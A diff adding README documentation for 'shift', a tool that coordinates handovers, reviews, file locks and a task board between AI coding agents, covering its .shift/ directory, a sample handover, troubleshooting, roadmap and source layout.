+| `notify` | boolean | `false` | Desktop notifications, see [Notifications](#notifications) |
+| `notify_command` | list of strings | `[]` | Custom notifier command; title and message are appended |
+
+Missing keys fall back to the defaults, so an old config keeps working.
+
+## The `.shift/` directory
+
+```
+.shift/
+  config.yml
+  .gitignore              ignores locks.json, presence.json, dashboard.html, .mutex/, *.tmp
+  SUMMARY.md              rolling project summary written by compaction
+  handovers/<id>.md
+  reviews/<id>.md
+  notes/<id>.md
+  tasks/<id>.md           the task board
+  archive/                compacted handovers, reviews and notes (same layout)
+  locks.json              active locks (ephemeral)
+  presence.json           last heartbeat per agent (ephemeral)
+  dashboard.html          written by shiftctl ui (ephemeral)
+  log.jsonl               append-only event log
+```
+
+Ids sort in creation order: `ho-20261128-173012402-9c1e` is a handover created at 17:30:12.402 UTC
+on 2026-11-28, followed by 4 random hex digits. `rv-...` is a review, `nt-...` a note, `tk-...` a task.
+
+Each document is markdown with YAML frontmatter. **The frontmatter is the source of truth**; the
+body is a human-readable rendering, regenerated on every write. Edit the frontmatter if you must
+fix something by hand.
+
+Example handover:
+
+```markdown
+---
+id: ho-20261128-173012402-9c1e
+from: claude
+to: codex
+status: disputed
+created: 2026-11-28T17:30:12.402Z
+goal: Add email/password login to the web app
+done:
+  - text: Login form renders at /login
+    evidence: "npm test -- login.spec.ts: 4 passed"
+    cmd: npm test -- login.spec.ts
+  - text: POST /api/login returns a session cookie
+    evidence: src/api/login.ts:12-48, commit 3f2a91c
+not_done:
+  - "Password reset flow: not started"
+next_steps:
+  - Add rate limiting to /api/login
+risks:
+  - Session secret is read from .env; missing in CI
+verification:
+  - "npm test: 31 passed, 0 failed"
+files:
+  - src/api/login.ts
+  - src/pages/login.tsx
+git:
+  branch: feature/login
+  head: 3f2a91c7d0...
+  base: 8e01b44a92...
+  dirty: false
+  files:
+    - src/api/login.ts
+    - src/pages/login.tsx
+reviews:
+  - rv-20261128-181544601-02af
+acked_by: codex
+acked_at: 2026-11-28T18:02:10.118Z
+---
+
+# Handover ho-20261128-173012402-9c1e
+
+**claude** → **codex** · 2026-11-28T17:30:12.402Z · status **disputed**, acked by **codex** at ...
+
+## Done (claims)
+0. Login form renders at /login
+   - evidence: npm test -- login.spec.ts: 4 passed
+   - check: `npm test -- login.spec.ts`
+1. POST /api/login returns a session cookie
+   - evidence: src/api/login.ts:12-48, commit 3f2a91c
+...
+```
+
+Each line in `log.jsonl` is one event:
+
+```json
+{"ts":"2026-11-28T18:15:44.601Z","agent":"codex","type":"handover.review","ref":"ho-20261128-173012402-9c1e","summary":"disputed (1 disputed)"}
+```
+
+Event types: `handover.create`, `handover.ack`, `handover.review`, `note.<kind>`, `lock.claim`,
+`lock.auto` (first auto lock on a file; renewals are not logged), `lock.release`, `compact`,
+`task.add`, `task.take`, `task.update`, `task.reopen`, `worktree.add`, `worktree.remove`.
+
+## Should I commit `.shift/`?
+
+- **Yes**, if you want the history of handovers, reviews and decisions in git, shared across
+  machines and teammates. `locks.json` and the mutex stay out through `.shift/.gitignore`.
+- **No**, if the agents' notes are personal scratch. Add `.shift/` to your project's `.gitignore`.
+
+Do not put secrets in handovers or notes. They are plain text, and committed if you commit `.shift/`.
+
+## Troubleshooting
+
+**The agent shows up as `unknown`.** Its MCP client does not report a name. Set `SHIFT_AGENT` in
+the environment the agent runs in, or in the MCP server config (`"env": { "SHIFT_AGENT": "name" }`).
+
+**Two Claude sessions see each other as the same agent.** Both are `claude`. Start each with its
+own `SHIFT_AGENT`.
+
+**The session start context does not appear.** The hook is silent until `.shift/` exists. Run
+`shiftctl init`, or make any shift write first. Check that the plugin is enabled with `/plugin`.
+
+**`.shift/` was created in the wrong directory.** The server looks for an existing `.shift/` upward
+from where it starts, then for the git root. Set `SHIFT_ROOT`, or run `shiftctl init` in the right
+directory first.
+
+**An edit is blocked by a lock that should be gone.** Run `shiftctl status` to see the holder and
+expiry. Ask the holder to release it, wait for it to expire, or set `lock_mode: ask` temporarily.
+As a last resort, delete the entry from `.shift/locks.json`.
+
+**Another agent is blocked by a file Claude edited a while ago.** That is an auto lock. It expires
+`auto_claim_ttl_minutes` after Claude's last edit of the file, and is released when the Claude
+session ends or Claude writes a handover. Lower the TTL, or set `auto_claim: false`.
+
+**`shift_verify` says "NOT RUN".** The command is not in `verify_allow`, or it contains shell
+metacharacters. Run it yourself, or add its prefix to `verify_allow` if you trust it. Commands with
+`&&` or pipes never run automatically: wrap them in a script and allowlist the script.
+
+**The `Stop` hook reminder is annoying in a long conversation.** Raise `remind_interval_minutes`, or
+set `remind_handover: false`.
+
+**`timed out waiting for .../.mutex`.** A process died while holding the mutex. It is broken
+automatically after 10 seconds; if it persists, delete `.shift/.mutex/`.
+
+## Roadmap
+
+Planned or under consideration:
+
+- **Merge assist.** `shiftctl worktree merge NAME` that refuses unless the branch's last handover is
+  `verified`.
+- **Cursor hooks adapter**, once its hook format is documented well enough.
+- **Git trailers.** `Shift-Handover: ho-...` in commit messages, linking commits to handovers.
+
+## Development
+
+```bash
+npm install
+npm test            # vitest
+npm run typecheck   # tsc --noEmit
+npm run build       # bundles src/cli.ts to dist/shiftctl.mjs
+```
+
+Commit `dist/` after building: the plugin runs `dist/shiftctl.mjs` directly, without `npm install`.
+
+Source layout:
+
+| File | Role |
+|------|------|
+| `src/store.ts` | Core: handovers, reviews, notes, locks, presence, compaction, event log |
+| `src/mcp.ts` | MCP server and tool definitions |
+| `src/hooks.ts` | `SessionStart`, `PreToolUse` (lock check, auto-claim, apply_patch parsing), `SessionEnd`, `Stop`; output for Claude Code, Gemini CLI, Codex |
+| `src/summary.ts` | The status overview used by `shift_status` and the hook |
+| `src/render.ts` | Frontmatter documents and markdown rendering |
+| `src/verify.ts` | Claim command allowlist, execution and verdicts |
+| `src/tasks.ts` | Task board: add, take, update, dependencies, ready tasks |
+| `src/stats.ts` | Per-agent track record |
+| `src/worktree.ts` | Git worktree add / list / remove |
+| `src/dashboard.ts` | `shiftctl ui` HTML |
+| `src/notify.ts` | Desktop notifications |
+| `src/hooksconfig.ts` | Paste-ready hook configs for Gemini CLI and Codex |
+| `src/git.ts` | Git branch, HEAD, changed files |
+| `src/identity.ts` | Agent name resolution |
+| `src/fsutil.ts` | Atomic writes, mutex, ids |
+| `src/cli.ts` | `shiftctl` entry point |
+| `docs/design.md` | Design notes |
+
+Validate the plugin manifest with `claude plugin validate .`.
+
+## License
+
+MIT
